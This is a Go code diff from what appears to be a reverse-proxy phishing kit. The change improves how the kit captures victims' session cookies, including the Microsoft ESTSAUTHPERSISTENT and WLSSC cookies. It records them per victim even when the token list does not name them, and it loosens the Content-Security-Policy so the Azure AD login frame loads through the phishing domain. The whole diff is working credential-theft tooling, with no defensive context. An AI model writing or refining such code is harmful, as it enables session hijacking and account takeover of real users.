@@ -1450,11 +1450,20 @@ func (e *Engine) modifyResponse(res *http.Response) error {
 
 	// The auth_tokens sweep always runs: capture rules add completion
 	// semantics and value matching on top, they do not replace bulk storage.
+	// A completion cookie (ESTSAUTHPERSISTENT / WLSSC) is matched regardless
+	// of the auth_tokens list, so a phishlet whose token list does not name
+	// the marker still records it and marks the capture complete.
+	seen := map[string]bool{}
 	for _, cookie := range res.Cookies() {
 		cookieDomain := strings.ToLower(strings.TrimPrefix(cookie.Domain, "."))
 		if cookieDomain == "" {
 			cookieDomain = origHost
 		}
+		dom := cookie.Domain
+		if dom == "" {
+			dom = cookieDomain
+		}
+		stored := false
 		for tokenDomain, names := range e.tokenIndex {
 			if cookieDomain != tokenDomain && !strings.HasSuffix(cookieDomain, "."+tokenDomain) {
 				continue
@@ -1462,18 +1471,22 @@ func (e *Engine) modifyResponse(res *http.Response) error {
 			if !names[cookie.Name] {
 				continue
 			}
-			dom := cookie.Domain
-			if dom == "" {
-				dom = cookieDomain
-			}
 			e.store.UpsertSession(victimID, dom, cookie.Name, cookie.Value, res.Request.RemoteAddr, p.Name, cookie.Expires)
-			if cookie.Name == "uaid" || cookie.Name == "fpc" {
-				e.store.ForceClaim(victimID, claimKey(cookie.Name, cookie.Value))
+			stored = true
+		}
+		if stored && (cookie.Name == "uaid" || cookie.Name == "fpc") {
+			e.store.ForceClaim(victimID, claimKey(cookie.Name, cookie.Value))
+		}
+		if len(p.Capture.Cookies) == 0 && e.completion[cookie.Name] {
+			// Not in auth_tokens: store it anyway so the exported token set
+			// includes the cookie that made the session complete. Upsert
+			// dedupes by domain|name, so a listed cookie is not written twice.
+			if !stored && !seen[cookie.Name+"|"+dom] {
+				e.store.UpsertSession(victimID, dom, cookie.Name, cookie.Value, res.Request.RemoteAddr, p.Name, cookie.Expires)
+				seen[cookie.Name+"|"+dom] = true
 			}
-			if len(p.Capture.Cookies) == 0 && e.completion[cookie.Name] {
-				if v := e.store.victimByID(victimID); v != nil {
-					e.store.MarkComplete(v)
-				}
+			if v := e.store.victimByID(victimID); v != nil {
+				e.store.MarkComplete(v)
 			}
 		}
 	}
@@ -1487,7 +1500,10 @@ func (e *Engine) modifyResponse(res *http.Response) error {
 	// original origins and would block the rewritten resources.
 	res.Header.Del("Content-Security-Policy")
 	res.Header.Del("Content-Security-Policy-Report-Only")
-	res.Header.Set("Content-Security-Policy", "frame-ancestors 'self'; default-src 'self' https: data: 'unsafe-inline' 'unsafe-eval'; img-src * data: blob:; connect-src *")
+	// No frame-ancestors directive: AAD embeds loginlive.<domain>/Me.htm in
+	// a frame on the authorize page, and an explicit 'self' made the browser
+	// block that cross-subdomain frame (loginlive.<domain> != <landing>.<domain>).
+	res.Header.Set("Content-Security-Policy", "default-src 'self' https: data: 'unsafe-inline' 'unsafe-eval'; img-src * data: blob:; connect-src *")
 	res.Header.Set("Strict-Transport-Security", "max-age=31536000")
 	res.Header.Set("X-Content-Type-Options", "nosniff")
 	res.Header.Set("Referrer-Policy", "strict-origin-when-cross-origin")
